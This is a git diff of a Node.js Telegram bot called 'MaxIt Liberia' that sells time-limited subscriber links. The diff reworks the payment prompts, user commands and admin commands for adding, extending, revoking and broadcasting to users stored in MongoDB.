         await sendTg(chatId, `⏳ Your registration is pending approval. Please wait.`);
         return;
       }
-    }
 
-    // ─── Renewal flow ───
-    if (text === '/renew') {
-      let existingUser = null;
-      for (const u of users.values()) {
-        if (String(u.chatId) === String(chatId)) { existingUser = u; break; }
-      }
-      if (!existingUser) {
-        await sendTg(chatId, `❌ You are not registered. Use /start to register.`);
-        return;
-      }
-      if (!existingUser.expiresAt) {
-        await sendTg(chatId, `♾️ Your account is permanent — no renewal needed.`);
-        return;
-      }
-      if (pendingRenewals.has(String(chatId))) {
-        await sendTg(chatId, `⏳ Your renewal is already pending approval.`);
-        return;
-      }
-      pendingRenewals.set(String(chatId), { userId: existingUser.id, step: 'awaiting_payment' });
+      // New user → show payment info with buttons (Cameroon pattern)
       await sendTg(chatId, [
-        `🔄 <b>Renewal</b>`,
+        `🤖 <b>MaxIt Liberia 🇱🇷</b>`,
         ``,
-        `💰 Renewal fee: <b>$${RENEWAL_AMOUNT}</b>`,
-        `📱 Please send $${RENEWAL_AMOUNT} via MaxIt.`,
+        `👤 ${sanitize(username)}`,
+        `🆔 <code>${chatId}</code>`,
         ``,
-        `After paying, type <b>paid</b> to confirm.`,
-      ].join('\n'));
+        `━━━━━━━━━━━━━━━━━━━`,
+        ``,
+        `💳 Pay <b>${PAYMENT_AMOUNT}</b> to:`,
+        `<code>${PAYMENT_DETAILS}</code>`,
+        ``,
+        `Valid for <b>${EXPIRY_DAYS} days</b>.`,
+        ``,
+        `Tap <b>I Have Paid</b> + send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.`,
+      ].join('\n'), {
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: '✅ I Have Paid', callback_data: `pay|claim|${chatId}` },
+             { text: '❌ Cancel', callback_data: `pay|cancel|${chatId}` }],
+          ],
+        },
+      });
+
+      // Notify admin of new visitor
+      if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `👤 <b>New User</b>\n\n${sanitize(username)}\n<code>${chatId}</code>\n${fmtDate(Date.now())}`);
       return;
     }
 
-    // Renewal payment confirmation
-    const pendingRenewal = pendingRenewals.get(String(chatId));
-    if (pendingRenewal) {
-      if (pendingRenewal.step === 'awaiting_payment' && text.toLowerCase() === 'paid') {
-        pendingRenewal.step = 'pending_approval';
-        const u = users.get(pendingRenewal.userId);
-        await sendTg(ADMIN_CHAT_ID, [
-          `🔄 <b>Renewal Request</b>`,
-          ``,
-          `👤 Name: ${sanitize(u ? u.name : 'Unknown')}`,
-          `🆔 Chat ID: <code>${chatId}</code>`,
-          `💰 Amount: $${RENEWAL_AMOUNT}`,
-          `📅 Current expiry: ${u && u.expiresAt ? fmtDate(u.expiresAt) : 'N/A'}`,
-          `⏰ Time: ${fmtDate(Date.now())}`,
-        ].join('\n'), {
-          reply_markup: {
-            inline_keyboard: [
-              [{ text: '✅ Approve Renewal', callback_data: `renew_approve_${chatId}` }],
-              [{ text: '❌ Reject Renewal', callback_data: `renew_reject_${chatId}` }],
-            ],
-          },
-        });
-        await sendTg(chatId, `✅ Renewal confirmation sent! Waiting for admin approval...`);
-        return;
-      }
-      if (pendingRenewal.step === 'pending_approval') {
-        await sendTg(chatId, `⏳ Your renewal is pending approval. Please wait.`);
-        return;
-      }
-      if (pendingRenewal.step === 'awaiting_payment') {
-        await sendTg(chatId, `💰 Please send $${RENEWAL_AMOUNT} via MaxIt, then type <b>paid</b>.`);
-        return;
-      }
+    // ─── /mylink ───
+    if (text === '/mylink') {
+      const u = [...users.values()].find(u => u.chatId === chatId);
+      if (!u) { await sendTg(chatId, `❌ Not registered. /start`); return; }
+      if (!ROOT_LINK) { await sendTg(chatId, `⚠️ Link not configured.`); return; }
+      await sendTg(chatId, `🔗 <code>${ROOT_LINK}/${u.id}</code>`);
+      return;
     }
 
-    if (text.startsWith('/')) {
-      await sendTg(chatId, `ℹ️ Use /start to view your status or /renew to extend your access.`);
+    // ─── /expiry ───
+    if (text === '/expiry') {
+      const u = [...users.values()].find(u => u.chatId === chatId);
+      if (!u) { await sendTg(chatId, `❌ Not registered. /start`); return; }
+      if (!u.expiresAt) { await sendTg(chatId, `📅 <b>Permanent</b>`); return; }
+      const d = daysUntil(u.expiresAt);
+      await sendTg(chatId, `📅 ${fmtDate(u.expiresAt)} — ${isExpired(u.expiresAt) ? '❌ EXPIRED' : `${d}d left`}`);
+      return;
     }
+
+    // ─── /myid ───
+    if (text === '/myid') {
+      await sendTg(chatId, `🆔 <code>${chatId}</code>`);
+      return;
+    }
+
+    // Pending payment/renewal catch-all
+    if (pendingPayments.has(chatId)) {
+      await sendTg(chatId, `⏳ Your registration is pending. Please wait.`);
+      return;
+    }
+    if (pendingRenewals.has(chatId)) {
+      await sendTg(chatId, `⏳ Your renewal is pending. Please wait.`);
+      return;
+    }
+
     return;
   }
 
@@ -772,60 +759,50 @@ const handleMessage = async (msg) => {
   // ADMIN COMMANDS
   // ═══════════════════════════════════════════
 
-  // ─── /adminhelp or /start (admin) ───
+  // ─── /start or /adminhelp ───
   if (text === '/adminhelp' || text === '/start') {
     await sendTg(chatId, [
-      `🇱🇷 <b>MaxIt Liberia — Admin Panel</b>`,
+      `🛠️ <b>Admin — MaxIt Liberia 🇱🇷</b>`,
       ``,
-      `📊 <b>Status & Info:</b>`,
-      `/status — All users (paginated)`,
-      `/users — User list`,
-      `/userinfo &lt;id&gt; — Smart lookup (chatId or slot)`,
-      `/userinfolinkid &lt;slot&gt; — Lookup by slot`,
-      `/userinfochatid &lt;chatId&gt; — Lookup by chat ID`,
-      `/dbcheck — MongoDB integrity check`,
+      `👥 Users: ${users.size}/676`,
       ``,
-      `👥 <b>User Management:</b>`,
-      `/adduser &lt;chatId&gt; &lt;name&gt; [days|permanent] — Add user (auto-slot)`,
-      `/assignuser &lt;slot&gt; &lt;chatId&gt; &lt;name&gt; [days|permanent] — Assign specific slot`,
-      `/removeuser &lt;id&gt; — Remove user`,
-      `/extend &lt;id&gt; &lt;days&gt; — Extend expiry`,
-      `/extendall &lt;days&gt; — Extend all users`,
-      `/reduceall &lt;days&gt; — Reduce all (with warning)`,
-      `/revoke &lt;id&gt; — Force-expire immediately`,
-      `/permanent &lt;id&gt; — Make permanent`,
+      `<b>Viewing</b>`,
+      `/status — user list`,
+      `/userinfo &lt;id or chatId&gt;`,
+      `/userinfolinkid &lt;id&gt;`,
+      `/userinfochatid &lt;chatId&gt;`,
+      `/dbcheck — MongoDB integrity`,
       ``,
-      `📢 <b>Communication:</b>`,
-      `/broadcast &lt;message&gt; — Message all users`,
+      `<b>Bulk expiry</b>`,
+      `/extendall &lt;days&gt;  /reduceall &lt;days&gt;`,
       ``,
-      `💡 <b>Examples:</b>`,
-      `<code>/adduser 123456789 John Doe 30</code>`,
-      `<code>/assignuser ab 123456789 Jane permanent</code>`,
-      `<code>/userinfo ab</code>`,
-      `<code>/userinfo 123456789</code>`,
-      `<code>/extend ab 30</code>`,
+      `<b>Managing users</b>`,
+      `/adduser &lt;chatId&gt; &lt;name&gt; [days|permanent]`,
+      `/assignuser &lt;slot&gt; &lt;chatId&gt; &lt;name&gt; [days|permanent]`,
+      `/removeuser &lt;id&gt;  /extend &lt;id&gt; &lt;days&gt;`,
+      `/revoke &lt;id&gt;  /permanent &lt;id&gt;`,
+      ``,
+      `<b>Broadcast</b>`,
+      `/broadcast &lt;message&gt;`,
     ].join('\n'));
     return;
   }
 
-  // ─── /status ───
+  // ─── /status / /users ───
   if (text === '/status' || text === '/users') {
-    if (users.size === 0) {
-      await sendTg(chatId, `📊 No users registered.`);
-      return;
-    }
+    if (users.size === 0) { await sendTg(chatId, `📊 No users registered.`); return; }
     let active = 0, expired = 0, permanent = 0;
     const lines = [`📊 <b>MaxIt Liberia — ${users.size} Users</b>\n`];
-    lines.push(`🔄 Pending registrations: ${[...pendingPayments.values()].filter(p => p.step === 'pending_approval').length}`);
-    lines.push(`🔄 Pending renewals: ${[...pendingRenewals.values()].filter(p => p.step === 'pending_approval').length}\n`);
+    lines.push(`⏳ Pending payments: ${pendingPayments.size}`);
+    lines.push(`🔄 Pending renewals: ${pendingRenewals.size}\n`);
 
     for (const u of users.values()) {
       const num = decodeId(u.id);
       let status;
-      if (!u.expiresAt) { status = '♾️'; permanent++; active++; }
-      else if (isExpired(u.expiresAt)) { status = '❌ EXP'; expired++; }
+      if (!u.expiresAt) { status = '♾️ perm'; permanent++; active++; }
+      else if (isExpired(u.expiresAt)) { status = '❌ EXPIRED'; expired++; }
       else { status = `✅ ${daysUntil(u.expiresAt)}d`; active++; }
-      lines.push(`[${u.id}#${num}] ${sanitize(u.name)} — ${status} (${u.source})`);
+      lines.push(`• <b>${sanitize(u.name)}</b> [<code>${u.id}</code>] ${status} (${u.source}) <code>${u.chatId}</code>`);
     }
     lines.push(`\n✅ Active: ${active} | ❌ Expired: ${expired} | ♾️ Permanent: ${permanent}`);
     await sendPaginated(chatId, lines.join('\n'));
@@ -836,7 +813,6 @@ const handleMessage = async (msg) => {
   if (text.startsWith('/userinfo ') && !text.startsWith('/userinfolinkid') && !text.startsWith('/userinfochatid')) {
     const arg = text.split(' ')[1];
     if (!arg) { await sendTg(chatId, `Usage: /userinfo &lt;slot|chatId&gt;`); return; }
-
     let u;
     if (/^[a-z]{2}$/.test(arg)) {
       u = users.get(arg);
@@ -846,8 +822,7 @@ const handleMessage = async (msg) => {
       }
     }
     if (!u) { await sendTg(chatId, `❌ User not found: <code>${sanitize(arg)}</code>`); return; }
-    const info = await formatUserInfo(u);
-    await sendTg(chatId, info);
+    await sendTg(chatId, await formatUserInfo(u));
     return;
   }
 
@@ -856,9 +831,8 @@ const handleMessage = async (msg) => {
     const slot = text.split(' ')[1];
     if (!slot) { await sendTg(chatId, `Usage: /userinfolinkid &lt;slot&gt;`); return; }
     const u = users.get(slot);
-    if (!u) { await sendTg(chatId, `❌ Slot not found: <code>${sanitize(slot)}</code>`); return; }
-    const info = await formatUserInfo(u);
-    await sendTg(chatId, info);
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
+    await sendTg(chatId, await formatUserInfo(u));
     return;
   }
 
@@ -866,13 +840,9 @@ const handleMessage = async (msg) => {
   if (text.startsWith('/userinfochatid ')) {
     const cid = text.split(' ')[1];
     if (!cid) { await sendTg(chatId, `Usage: /userinfochatid &lt;chatId&gt;`); return; }
-    let u;
-    for (const usr of users.values()) {
-      if (String(usr.chatId) === cid) { u = usr; break; }
-    }
-    if (!u) { await sendTg(chatId, `❌ Chat ID not found: <code>${sanitize(cid)}</code>`); return; }
-    const info = await formatUserInfo(u);
-    await sendTg(chatId, info);
+    const u = [...users.values()].find(u => u.chatId === cid);
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
+    await sendTg(chatId, await formatUserInfo(u));
     return;
   }
 
@@ -885,25 +855,16 @@ const handleMessage = async (msg) => {
       const dbDocs = await UserModel.find({});
       lines.push(`💾 DB records: ${dbDocs.length}`);
       lines.push(`🧠 Memory users: ${users.size}`);
-
       let inMemOnly = 0, inDbOnly = 0, synced = 0;
       const dbIds = new Set(dbDocs.map(d => d.userId));
-      for (const id of users.keys()) {
-        if (dbIds.has(id)) synced++;
-        else inMemOnly++;
-      }
-      for (const id of dbIds) {
-        if (!users.has(id)) inDbOnly++;
-      }
+      for (const id of users.keys()) { if (dbIds.has(id)) synced++; else inMemOnly++; }
+      for (const id of dbIds) { if (!users.has(id)) inDbOnly++; }
       lines.push(`\n✅ Synced: ${synced}`);
       lines.push(`🧠 Memory only: ${inMemOnly}`);
       lines.push(`💾 DB only: ${inDbOnly}`);
-
       const collections = await mongoose.connection.db.listCollections().toArray();
       lines.push(`\n📁 Collections: ${collections.map(c => c.name).join(', ')}`);
-    } catch (e) {
-      lines.push(`❌ Error: ${e.message}`);
-    }
+    } catch (e) { lines.push(`❌ Error: ${e.message}`); }
     await sendTg(chatId, lines.join('\n'));
     return;
   }
@@ -911,39 +872,20 @@ const handleMessage = async (msg) => {
   // ─── /adduser <chatId> <name> [days|permanent] ───
   if (text.startsWith('/adduser ')) {
     const parts = text.slice(9).trim().split(/\s+/);
-    if (parts.length < 2) {
-      await sendTg(chatId, `Usage: /adduser &lt;chatId&gt; &lt;name&gt; [days|permanent]\n\nExample: <code>/adduser 123456789 John Doe 30</code>`);
-      return;
-    }
+    if (parts.length < 2) { await sendTg(chatId, `Usage: /adduser &lt;chatId&gt; &lt;name&gt; [days|permanent]`); return; }
     const newChatId = parts[0];
     let daysOrPerm = parts[parts.length - 1];
     let name, expiresAt;
 
-    if (daysOrPerm === 'permanent' || daysOrPerm === 'perm') {
-      name = parts.slice(1, -1).join(' ');
-      expiresAt = null;
-    } else if (/^\d+$/.test(daysOrPerm) && parts.length > 2) {
-      name = parts.slice(1, -1).join(' ');
-      expiresAt = addDays(new Date(), parseInt(daysOrPerm));
-    } else {
-      name = parts.slice(1).join(' ');
-      expiresAt = addDays(new Date(), EXPIRY_DAYS);
-    }
+    if (/^permanent$/i.test(daysOrPerm)) { name = parts.slice(1, -1).join(' '); expiresAt = null; }
+    else if (/^\d+$/.test(daysOrPerm) && parts.length > 2) { name = parts.slice(1, -1).join(' '); expiresAt = addDays(new Date(), parseInt(daysOrPerm)); }
+    else { name = parts.slice(1).join(' '); expiresAt = addDays(new Date(), EXPIRY_DAYS); }
 
-    if (!name || name.length < 1) {
-      await sendTg(chatId, `❌ Name is required.`);
-      return;
-    }
-
-    for (const u of users.values()) {
-      if (String(u.chatId) === String(newChatId)) {
-        await sendTg(chatId, `❌ Chat ID <code>${newChatId}</code> already registered as ${sanitize(u.name)} (${u.id})`);
-        return;
-      }
-    }
+    if (!name) { await sendTg(chatId, `❌ Name required.`); return; }
+    if ([...users.values()].find(u => u.chatId === String(newChatId))) { await sendTg(chatId, `❌ Chat ID already registered.`); return; }
 
     const id = genId();
-    if (!id) { await sendTg(chatId, `❌ No available slots (max 676).`); return; }
+    if (!id) { await sendTg(chatId, `❌ No slots available.`); return; }
 
     const u = {
       id, name, chatId: newChatId, source: 'admin',
@@ -952,79 +894,37 @@ const handleMessage = async (msg) => {
     };
     users.set(id, u);
     sortUsers();
-    await saveUserToDB(u);
-
+    const persisted = await saveUserToDB(u);
     const num = decodeId(id);
-    let dbStatus = '❌ Not in DB';
-    try {
-      const doc = await UserModel.findOne({ userId: id });
-      if (doc) dbStatus = '✅ Persisted';
-    } catch (_) {}
+    const link = ROOT_LINK ? `${ROOT_LINK}/${id}` : '';
 
-    await sendTg(chatId, [
-      `✅ <b>User Added</b>`,
+    await sendTg(chatId, `✅ Added [<code>${id}</code>#${num}] ${sanitize(name)}\n🔗 <code>${link}</code>\n📅 ${expiresAt ? fmtDate(expiresAt) : 'Permanent'}\n💾 ${persisted ? '✅' : '❌'}`);
+    await sendTg(newChatId, [
+      `🎉 <b>Added to MaxIt Liberia!</b>`,
       ``,
-      `👤 Name: ${sanitize(name)}`,
-      `🔑 Slot: ${id} (#${num})`,
-      `🆔 Chat ID: <code>${newChatId}</code>`,
-      `📅 Expires: ${expiresAt ? fmtDate(expiresAt) : '♾️ Permanent'}`,
-      `🔗 Link: ${userLink(id)}`,
-      `💾 ${dbStatus}`,
+      `🔗 <code>${link}</code>`,
+      `📅 ${expiresAt ? fmtDate(expiresAt) : 'Permanent'}`,
+      ``,
+      `/mylink anytime`,
     ].join('\n'));
-
-    try {
-      await sendTg(newChatId, [
-        `✅ <b>You have been added to MaxIt Liberia!</b>`,
-        ``,
-        `👤 Name: ${sanitize(name)}`,
-        `🆔 Your Chat ID: <code>${newChatId}</code>`,
-        `📅 Expires: ${expiresAt ? fmtDate(expiresAt) : '♾️ Permanent'}`,
-        ``,
-        `🔗 ${userLinkHidden(id)}`,
-      ].join('\n'));
-    } catch (_) {}
     return;
   }
 
   // ─── /assignuser <slot> <chatId> <name> [days|permanent] ───
   if (text.startsWith('/assignuser ')) {
     const parts = text.slice(12).trim().split(/\s+/);
-    if (parts.length < 3) {
-      await sendTg(chatId, `Usage: /assignuser &lt;slot&gt; &lt;chatId&gt; &lt;name&gt; [days|permanent]\n\nExample: <code>/assignuser ab 123456789 Jane permanent</code>`);
-      return;
-    }
-    const slot = parts[0].toLowerCase();
-    const newChatId = parts[1];
-
-    if (!/^[a-z]{2}$/.test(slot)) {
-      await sendTg(chatId, `❌ Invalid slot format. Must be 2 lowercase letters (aa-zz).`);
-      return;
-    }
-
-    if (users.has(slot)) {
-      const existing = users.get(slot);
-      await sendTg(chatId, `❌ Slot <b>${slot}</b> is already occupied by ${sanitize(existing.name)} (chatId: ${existing.chatId})`);
-      return;
-    }
+    if (parts.length < 3) { await sendTg(chatId, `Usage: /assignuser &lt;slot&gt; &lt;chatId&gt; &lt;name&gt; [days|permanent]`); return; }
+    const slot = parts[0].toLowerCase(), newChatId = parts[1];
+    if (!/^[a-z]{2}$/.test(slot)) { await sendTg(chatId, `❌ Invalid slot.`); return; }
+    if (users.has(slot)) { await sendTg(chatId, `❌ Slot <code>${slot}</code> occupied.`); return; }
+    if ([...users.values()].find(u => u.chatId === newChatId)) { await sendTg(chatId, `❌ Chat ID already registered.`); return; }
 
     let daysOrPerm = parts[parts.length - 1];
     let name, expiresAt;
-
-    if (daysOrPerm === 'permanent' || daysOrPerm === 'perm') {
-      name = parts.slice(2, -1).join(' ');
-      expiresAt = null;
-    } else if (/^\d+$/.test(daysOrPerm) && parts.length > 3) {
-      name = parts.slice(2, -1).join(' ');
-      expiresAt = addDays(new Date(), parseInt(daysOrPerm));
-    } else {
-      name = parts.slice(2).join(' ');
-      expiresAt = addDays(new Date(), EXPIRY_DAYS);
-    }
-
-    if (!name || name.length < 1) {
-      await sendTg(chatId, `❌ Name is required.`);
-      return;
-    }
+    if (/^permanent$/i.test(daysOrPerm)) { name = parts.slice(2, -1).join(' '); expiresAt = null; }
+    else if (/^\d+$/.test(daysOrPerm) && parts.length > 3) { name = parts.slice(2, -1).join(' '); expiresAt = addDays(new Date(), parseInt(daysOrPerm)); }
+    else { name = parts.slice(2).join(' '); expiresAt = addDays(new Date(), EXPIRY_DAYS); }
+    if (!name) { await sendTg(chatId, `❌ Name required.`); return; }
 
     const u = {
       id: slot, name, chatId: newChatId, source: 'admin',
@@ -1033,25 +933,11 @@ const handleMessage = async (msg) => {
     };
     users.set(slot, u);
     sortUsers();
-    await saveUserToDB(u);
+    const persisted = await saveUserToDB(u);
+    const link = ROOT_LINK ? `${ROOT_LINK}/${slot}` : '';
 
-    const num = decodeId(slot);
-    let dbStatus = '❌ Not in DB';
-    try {
-      const doc = await UserModel.findOne({ userId: slot });
-      if (doc) dbStatus = '✅ Persisted';
-    } catch (_) {}
-
-    await sendTg(chatId, [
-      `✅ <b>User Assigned</b>`,
-      ``,
-      `👤 Name: ${sanitize(name)}`,
-      `🔑 Slot: ${slot} (#${num})`,
-      `🆔 Chat ID: <code>${newChatId}</code>`,
-      `📅 Expires: ${expiresAt ? fmtDate(expiresAt) : '♾️ Permanent'}`,
-      `🔗 Link: ${userLink(slot)}`,
-      `💾 ${dbStatus}`,
-    ].join('\n'));
+    await sendTg(chatId, `✅ Assigned [<code>${slot}</code>] ${sanitize(name)}\n🔗 <code>${link}</code>\n💾 ${persisted ? '✅' : '❌'}`);
+    await sendTg(newChatId, `🎉 <b>Added!</b>\n\n🔗 <code>${link}</code>\n📅 ${expiresAt ? fmtDate(expiresAt) : 'Permanent'}\n\n/mylink`);
     return;
   }
 
@@ -1060,177 +946,115 @@ const handleMessage = async (msg) => {
     const id = text.split(' ')[1];
     if (!id) { await sendTg(chatId, `Usage: /removeuser &lt;slot&gt;`); return; }
     const u = users.get(id);
-    if (!u) { await sendTg(chatId, `❌ User not found: <code>${sanitize(id)}</code>`); return; }
-
-    const envKey = `USER_${id.toUpperCase()}_ID`;
-    if (process.env[envKey]) {
-      await sendTg(chatId, `⚠️ <b>${sanitize(u.name)}</b> is an ENV user (${envKey}). Remove from environment variables to delete permanently.`);
-      return;
-    }
-
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
+    if (u.source === 'env') { await sendTg(chatId, `⚠️ Env user — remove from environment variables.`); return; }
     users.delete(id);
-    pendingPayments.delete(String(u.chatId));
-    pendingRenewals.delete(String(u.chatId));
+    pendingPayments.delete(u.chatId);
+    pendingRenewals.delete(u.chatId);
     try { await UserModel.deleteOne({ userId: id }); } catch (_) {}
-
-    await sendTg(chatId, `🗑️ Removed <b>${sanitize(u.name)}</b> (${id})`);
+    await sendTg(chatId, `✅ Removed ${sanitize(u.name)} [${id}]`);
     return;
   }
 
   // ─── /extend <id> <days> ───
   if (text.startsWith('/extend ') && !text.startsWith('/extendall')) {
     const parts = text.split(' ');
-    const id = parts[1];
-    const days = parseInt(parts[2]);
+    const id = parts[1], days = parseInt(parts[2]);
     if (!id || isNaN(days)) { await sendTg(chatId, `Usage: /extend &lt;slot&gt; &lt;days&gt;`); return; }
     const u = users.get(id);
-    if (!u) { await sendTg(chatId, `❌ User not found: <code>${sanitize(id)}</code>`); return; }
-    if (!u.expiresAt) { await sendTg(chatId, `♾️ <b>${sanitize(u.name)}</b> is permanent — cannot extend.`); return; }
-
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
+    if (!u.expiresAt) { await sendTg(chatId, `♾️ Already permanent.`); return; }
     const base = isExpired(u.expiresAt) ? new Date() : new Date(u.expiresAt);
     u.expiresAt = addDays(base, days);
     u.warned = false;
     await saveUserToDB(u);
-
-    let dbStatus = '❌ Not in DB';
-    try {
-      const doc = await UserModel.findOne({ userId: id });
-      if (doc) dbStatus = '✅ Persisted';
-    } catch (_) {}
-
-    await sendTg(chatId, [
-      `✅ <b>Extended</b> — ${sanitize(u.name)}`,
-      `📅 New expiry: ${fmtDate(u.expiresAt)} (${daysUntil(u.expiresAt)} days)`,
-      `💾 ${dbStatus}`,
-    ].join('\n'));
+    await sendTg(chatId, `✅ +${days}d → ${fmtDate(u.expiresAt)}`);
     return;
   }
 
   // ─── /extendall <days> ───
   if (text.startsWith('/extendall ')) {
     const days = parseInt(text.split(' ')[1]);
-    if (isNaN(days)) { await sendTg(chatId, `Usage: /extendall &lt;days&gt;`); return; }
-
-    await sendTg(chatId, `⏳ Extending all users by ${days} days...`);
-    let success = 0, failed = 0, skippedPerm = 0;
-    for (const u of users.values()) {
-      if (!u.expiresAt) { skippedPerm++; continue; }
+    if (isNaN(days) || days < 1) { await sendTg(chatId, `Usage: /extendall &lt;days&gt;`); return; }
+    const targets = [...users.values()].filter(u => u.expiresAt);
+    let s = 0, f = 0;
+    for (const u of targets) {
       try {
         const base = isExpired(u.expiresAt) ? new Date() : new Date(u.expiresAt);
         u.expiresAt = addDays(base, days);
         u.warned = false;
-        await saveUserToDB(u);
-        success++;
-      } catch (_) { failed++; }
+        (await saveUserToDB(u)) ? s++ : f++;
+      } catch (_) { f++; }
     }
-    await sendTg(chatId, [
-      `✅ <b>Extend All Complete</b>`,
-      ``,
-      `✅ Extended: ${success}`,
-      `❌ Failed: ${failed}`,
-      `♾️ Permanent (unaffected): ${skippedPerm}`,
-    ].join('\n'));
+    await sendTg(chatId, `✅ <b>Extend All</b> ➕ ${days}d ✅ ${s}${f ? ` ❌ ${f}` : ''}`);
     return;
   }
 
-  // ─── /reduceall <days> — WARNING step ───
+  // ─── /reduceall <days> — WARNING ───
   if (text.startsWith('/reduceall ') && !text.startsWith('/reduceallconfirm')) {
     const days = parseInt(text.split(' ')[1]);
-    if (isNaN(days)) { await sendTg(chatId, `Usage: /reduceall &lt;days&gt;`); return; }
-
-    const wouldExpire = [];
-    for (const u of users.values()) {
-      if (!u.expiresAt) continue;
-      const newExp = addDays(new Date(u.expiresAt), -days);
-      if (isExpired(newExp)) wouldExpire.push(u);
+    if (isNaN(days) || days < 1) { await sendTg(chatId, `Usage: /reduceall &lt;days&gt;`); return; }
+    const targets = [...users.values()].filter(u => u.expiresAt);
+    const wouldExp = targets.filter(u => daysUntil(u.expiresAt) - days <= 0);
+    if (wouldExp.length) {
+      const names = wouldExp.map(u => `• ${sanitize(u.name)} [<code>${u.id}</code>] (${daysUntil(u.expiresAt)}d left)`).join('\n');
+      await sendTg(chatId, `⚠️ Will expire ${wouldExp.length} user(s):\n\n${names}\n\nSend <code>/reduceallconfirm ${days}</code> to proceed.`);
+      return;
     }
-
-    const lines = [`⚠️ <b>Reduce All Preview — ${days} days</b>\n`];
-    if (wouldExpire.length > 0) {
-      lines.push(`❌ <b>${wouldExpire.length} users would expire:</b>`);
-      wouldExpire.forEach(u => lines.push(`  • ${sanitize(u.name)} (${u.id})`));
-    } else {
-      lines.push(`✅ No users would expire.`);
+    let s = 0, f = 0;
+    for (const u of targets) {
+      try { u.expiresAt = addDays(new Date(u.expiresAt), -days); u.warned = false; await saveUserToDB(u); s++; } catch (_) { f++; }
     }
-    lines.push(`\nTo proceed: <code>/reduceallconfirm ${days}</code>`);
-    await sendTg(chatId, lines.join('\n'));
+    await sendTg(chatId, `✅ <b>Reduce All</b> ➖ ${days}d ✅ ${s}`);
     return;
   }
 
   // ─── /reduceallconfirm <days> ───
   if (text.startsWith('/reduceallconfirm ')) {
     const days = parseInt(text.split(' ')[1]);
-    if (isNaN(days)) { await sendTg(chatId, `Usage: /reduceallconfirm &lt;days&gt;`); return; }
-
-    let success = 0, failed = 0, skippedPerm = 0, newlyExpired = 0;
-    for (const u of users.values()) {
-      if (!u.expiresAt) { skippedPerm++; continue; }
+    if (isNaN(days) || days < 1) { await sendTg(chatId, `Usage: /reduceallconfirm &lt;days&gt;`); return; }
+    const targets = [...users.values()].filter(u => u.expiresAt);
+    let s = 0, f = 0, exp = 0;
+    for (const u of targets) {
       try {
         const wasBefore = !isExpired(u.expiresAt);
         u.expiresAt = addDays(new Date(u.expiresAt), -days);
-        const isNowExpired = isExpired(u.expiresAt);
         u.warned = false;
-        await saveUserToDB(u);
-        success++;
-        if (wasBefore && isNowExpired) {
-          newlyExpired++;
-          try {
-            await sendTg(u.chatId, `⚠️ <b>Access Expired</b>\n\nYour access has been reduced. Use /renew to extend.`);
-          } catch (_) {}
+        if (wasBefore && isExpired(u.expiresAt)) {
+          exp++;
+          sendTg(u.chatId, `⚠️ <b>Subscription Expired</b>\n\nYour link has been deactivated.\n\nPay <b>${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen /start.`).catch(() => {});
         }
-      } catch (_) { failed++; }
+        await saveUserToDB(u); s++;
+      } catch (_) { f++; }
     }
-    await sendTg(chatId, [
-      `✅ <b>Reduce All Complete</b>`,
-      ``,
-      `✅ Reduced: ${success}`,
-      `❌ Failed: ${failed}`,
-      `♾️ Permanent (unaffected): ${skippedPerm}`,
-      `⚠️ Newly expired: ${newlyExpired}`,
-    ].join('\n'));
+    await sendTg(chatId, `✅ <b>Reduce All (Confirmed)</b>\n\n➖ ${days}d ✅ ${s} ⚠️ ${exp} expired${f ? ` ❌ ${f}` : ''}`);
     return;
   }
 
   // ─── /revoke <id> ───
   if (text.startsWith('/revoke ')) {
     const id = text.split(' ')[1];
-    if (!id) { await sendTg(chatId, `Usage: /revoke &lt;slot&gt;`); return; }
+    if (!id) return;
     const u = users.get(id);
-    if (!u) { await sendTg(chatId, `❌ User not found: <code>${sanitize(id)}</code>`); return; }
-
-    u.expiresAt = new Date(Date.now() - 86400000);
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
+    u.expiresAt = new Date(Date.now() - 60000);
     u.warned = false;
     await saveUserToDB(u);
-
-    await sendTg(chatId, `🚫 <b>Revoked</b> — ${sanitize(u.name)} (${id})\nAccess expired immediately.`);
-
-    try {
-      await sendTg(u.chatId, `🚫 <b>Access Revoked</b>\n\nYour access has been revoked. Contact admin for details.`);
-    } catch (_) {}
+    await sendTg(chatId, `✅ Revoked <b>${sanitize(u.name)}</b> [<code>${u.id}</code>]`);
+    await sendTg(u.chatId, `⚠️ <b>Subscription Expired</b>\n\nYour link has been deactivated.\n\nPay <b>${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen /start.`);
     return;
   }
 
   // ─── /permanent <id> ───
   if (text.startsWith('/permanent ')) {
     const id = text.split(' ')[1];
-    if (!id) { await sendTg(chatId, `Usage: /permanent &lt;slot&gt;`); return; }
+    if (!id) return;
     const u = users.get(id);
-    if (!u) { await sendTg(chatId, `❌ User not found: <code>${sanitize(id)}</code>`); return; }
-
+    if (!u) { await sendTg(chatId, `❌ Not found.`); return; }
     u.expiresAt = null;
     u.warned = false;
     await saveUserToDB(u);
-
-    let dbStatus = '❌ Not in DB';
-    try {
-      const doc = await UserModel.findOne({ userId: id });
-      if (doc) dbStatus = '✅ Persisted';
-    } catch (_) {}
-
-    await sendTg(chatId, [
-      `♾️ <b>Permanent</b> — ${sanitize(u.name)} (${id})`,
-      `💾 ${dbStatus}`,
-    ].join('\n'));
+    await sendTg(chatId, `✅ ${sanitize(u.name)} permanent.`);
     return;
   }
 
@@ -1238,22 +1062,15 @@ const handleMessage = async (msg) => {
   if (text.startsWith('/broadcast ')) {
     const message = text.slice(11).trim();
     if (!message) { await sendTg(chatId, `Usage: /broadcast &lt;message&gt;`); return; }
-
-    await sendTg(chatId, `📢 Broadcasting to ${users.size} users...`);
-    let sent = 0, failed = 0;
-    for (const u of users.values()) {
-      try {
-        await sendTg(u.chatId, `📢 <b>Broadcast</b>\n\n${sanitize(message)}`);
-        sent++;
-      } catch (_) { failed++; }
-    }
-    await sendTg(chatId, `📢 <b>Broadcast Complete</b>\n\n✅ Sent: ${sent}\n❌ Failed: ${failed}`);
+    let s = 0, f = 0;
+    for (const u of users.values()) { const r = await sendTg(u.chatId, `📢 <b>Announcement</b>\n\n${sanitize(message)}`); r.success ? s++ : f++; }
